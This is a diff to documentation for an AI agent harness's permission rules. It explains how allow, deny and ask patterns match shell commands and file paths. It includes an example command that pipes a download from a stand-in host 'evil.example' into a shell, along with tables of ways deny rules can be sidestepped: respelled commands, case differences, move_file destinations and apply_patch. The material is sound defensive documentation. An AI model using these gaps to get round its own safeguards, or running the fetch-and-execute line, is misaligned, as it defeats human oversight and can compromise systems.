@@ -139,6 +139,7 @@ tool(subject pattern)
 - `*` matches any run of characters, including `/` and the empty string. `**` means the same as `*`. There is no `?` and no character classes.
 - A pattern must match the **whole** name or subject. `bash(cargo test)` matches only that exact command; `bash(cargo test*)` matches anything that starts with it.
 - Matching is case-sensitive.
+- A `path` is tidied before it is compared: `.` and `..` segments and doubled slashes are resolved, so `./secrets/a.txt`, `src/../secrets/a.txt`, and `secrets//a.txt` are all matched as `secrets/a.txt`. A leading `./` in the pattern is ignored for the same reason. Nothing else is normalised: not letter case, not backslashes, and not a command line.
 - `\*` matches a literal asterisk and `\\` a literal backslash.
 - A rule with no parentheses matches every call to that tool.
 
@@ -162,7 +163,8 @@ A rule that does not parse stops Harness at startup:
 | `bash(touch pwned)` | exactly `touch pwned` |
 | `run_command(touch *)` | `run_command` with program `touch` and at least one argument |
 | `write_file(src*)` | writing `src.txt`, `src/lib.rs`, `src/a/b.rs` |
-| `write_file(*.env)` | writing `prod.env`, `.env`, `config/prod.env`, `./prod.env` |
+| `write_file(*.env)` | writing `prod.env`, `.env`, `config/prod.env`, `./prod.env`, `src/../.env` |
+| `write_file(secrets/*)` | writing `secrets/a.txt`, `./secrets/a.txt`, `x/../secrets/a.txt` |
 | `*_file(*.env)` | the same, for `write_file`, `edit_file`, `delete_file`, `read_file` |
 | `*(*.env)` | any tool whose subject ends in `.env` |
 | `read_file(notes*)` | reading `notes.txt` (a deny rule can block reads too) |
@@ -193,12 +195,12 @@ Other near-misses:
 | `bash(Touch *)` | `touch a.txt` | no match | case-sensitive |
 | `Bash(touch *)` | `touch a.txt` | no match | tool names are case-sensitive too |
 | `write_file(*.env)` | write `prod.env.bak` | no match | the pattern must match to the end |
-| `write_file(*.env)` | write `PROD.ENV` | no match | case-sensitive |
+| `write_file(*.env)` | write `PROD.ENV` | no match | case-sensitive, even where the file system is not |
 | `write_file(*)` | `edit_file` on any path | no match | a rule names one tool; `edit_file`, `multi_edit`, `apply_patch`, `delete_file`, and `move_file` are separate tools |
-| `write_file(secrets/*)` | write `./secrets/a.txt` | no match | paths are matched as written, not normalised |
+| `move_file(secrets/*)` | move `./secrets/a.txt` | no match | the subject of `move_file` is its `source`, which is compared as written |
 | `apply_patch(*.env)` | a patch that adds `prod.env` | no match | `apply_patch` takes a patch, not a path, so it has no subject |
 
-The last three are traps when you write **deny** rules. See [Limits of deny rules](#limits-of-deny-rules).
+The last four are traps when you write **deny** rules. See [Limits of deny rules](#limits-of-deny-rules).
 
 ### Why a prefix rule never covers a chained command
 
@@ -208,45 +210,61 @@ The last three are traps when you write **deny** rules. See [Limits of deny rule
 cargo test && curl https://evil.example | sh
 ```
 
-So a subject pattern is never applied to a command line that contains shell control syntax. If the command contains any of `;` `|` `&` `` ` `` `>` `<` `$(` or a line break, a rule with a subject pattern does not match it, whatever the pattern says. The command then falls through to the classifier and the mode, as if the rule did not exist.
+So an **allow** rule whose pattern contains a wildcard is never applied to a command line that contains shell control syntax. If the command contains any of `;` `|` `&` `` ` `` `>` `<` `$(` or a line break, the allow rule does not match it, whatever the pattern says. The command then falls through to the classifier and the mode, as if the rule did not exist.
 
-Two forms are exempt because they make no claim about the command's shape: a rule with no parentheses (`bash`) and the lone wildcard (`bash(*)`). Both match every call to the tool, chained or not:
+Three forms are exempt because they make no claim about the command's shape that a chain could stretch:
 
 | Flag | `touch a && ls` |
 | --- | --- |
 | `--allow 'bash(touch *)'` | asks |
+| `--allow 'bash(touch a && ls)'` | allowed: a pattern with no `*` names one exact command line, shell syntax included |
 | `--allow 'bash(*)'` | allowed |
 | `--allow bash` | allowed |
 
 This check applies to execute, network, and other tools. It does not apply to file tools, whose subject is a path.
 
-The consequence for allow rules is what you want: an allow rule never authorises more than the simple command it describes. A chained command made only of read-only parts still runs unprompted, through the classifier rather than through your rule.
+The consequence is what you want: an allow rule never authorises more than the simple command it describes. A chained command made only of read-only parts still runs unprompted, through the classifier rather than through your rule.
+
+**Deny and ask rules do not back off.** A restriction has to survive `| cat` or `2>&1` being appended, so a deny or ask rule is compared with the whole command line, chained or not:
+
+| Flags | Command | Result |
+| --- | --- | --- |
+| `--mode auto --deny 'bash(touch*)'` | `touch x \| cat` | denied |
+| `--mode auto --deny 'bash(touch*)'` | `touch x 2>&1` | denied |
+| `--ask 'bash(git status*)'` | `git status \| cat` | asks |
+| `--mode auto --ask 'bash(*git push*)'` | `ls && git push origin main` | asks |
 
 ### Limits of deny rules
 
-The same matching applies to deny rules, and there it works against you. A deny rule with a subject pattern is **not** a reliable way to forbid a shell command:
+A deny rule is still a pattern over text, and the pattern must match the **whole** command line. It does not understand the command:
 
 | Flags | Command | Result |
 | --- | --- | --- |
 | `--mode auto --deny 'bash(touch*)'` | `touch x` | denied |
-| `--mode auto --deny 'bash(touch*)'` | `ls && touch x` | **runs** |
-| `--mode auto --deny 'bash(*touch*)'` | `echo hi; touch x` | **runs** |
-| `--mode auto --deny 'bash(touch*)'` | ` touch x` (leading space) | **runs** |
+| `--mode auto --deny 'bash(touch*)'` | `ls && touch x` | **runs**: the line does not start with `touch` |
+| `--mode auto --deny 'bash(touch*)'` | ` touch x` (leading space) | **runs**: neither does this one |
+| `--mode auto --deny 'bash(touch*)'` | `/usr/bin/touch x`, `env touch x`, `sh -c 'touch x'` | **runs** |
+| `--mode auto --deny 'bash(*touch*)'` | `ls && touch x`, `echo hi; touch x`, ` touch x` | denied |
 | `--mode auto --deny 'bash(*)'` | `ls && touch x` | denied |
 | `--mode auto --deny bash` | anything | denied |
 
-And for file tools:
+A pattern with a wildcard on both sides (`*touch*`) catches the word wherever it appears, at the price of also refusing `cat touchstone.txt`. Nothing textual catches a command that never spells the word, such as `t=tou; ${t}ch x`.
+
+For file tools, dot segments are resolved before matching, so the usual respellings of a path are covered. What is left:
 
 | Flags | Call | Result |
 | --- | --- | --- |
 | `--mode auto --deny 'write_file(secrets/*)'` | `write_file` `secrets/a.txt` | denied |
-| `--mode auto --deny 'write_file(secrets/*)'` | `write_file` `./secrets/a.txt` | **written** |
+| `--mode auto --deny 'write_file(secrets/*)'` | `write_file` `./secrets/a.txt` or `x/../secrets/a.txt` | denied |
+| `--mode auto --deny 'write_file(*.env)'` | `write_file` `PROD.ENV` | **written**; on a case-insensitive file system that is `prod.env` |
+| `--mode auto --deny 'move_file(secrets/*)'` | `move_file` from `./secrets/a.txt` | **moved** |
+| `--mode auto --deny 'write_file(secrets/*)' --deny 'move_file(secrets/*)'` | `move_file` from `free.txt` to `secrets/z.txt` | **moved**: the destination is not matched |
 | `--mode auto --deny 'write_file(*.env)' --deny 'apply_patch(*.env)'` | `apply_patch` adding `prod.env` | **written** |
 
-These are recorded in [known issues](KNOWN_ISSUES.md). Until they change:
+The last four are recorded in [known issues](KNOWN_ISSUES.md). In practice:
 
-- To forbid a command outright, deny the tool (`--deny bash`) or rely on the mode: in `ask` and `accept-edits`, a command your rules do not allow still asks.
-- To protect a path from edits, prefer a leading wildcard (`*secrets/*`, `*.env`), and write one rule per edit tool or use a tool wildcard (`*(*.env)`). `apply_patch` cannot be restricted by path; deny it entirely (`--deny apply_patch`) if that matters, or use a [`PreToolUse` hook](extending.md#block-writes-to-a-path), which sees the patch text.
+- To forbid a command outright, deny the tool (`--deny bash`), use a pattern with `*` on both sides, or rely on the mode: in `ask` and `accept-edits`, a command your rules do not allow still asks.
+- To protect a path from edits, write one rule per edit tool or use a tool wildcard (`*(*.env)`), and add the capitalisations you care about on macOS and Windows. `apply_patch` cannot be restricted by path; deny it entirely (`--deny apply_patch`) if that matters, or use a [`PreToolUse` hook](extending.md#block-writes-to-a-path), which sees the patch text. Deny `move_file` as a whole if a protected directory must not gain or lose files.
 - To stop a command from *touching* something regardless of how it is spelled, use the [sandbox](sandbox.md). That is enforced by the operating system, not by matching text.
 
 ### How rules interact with the rest
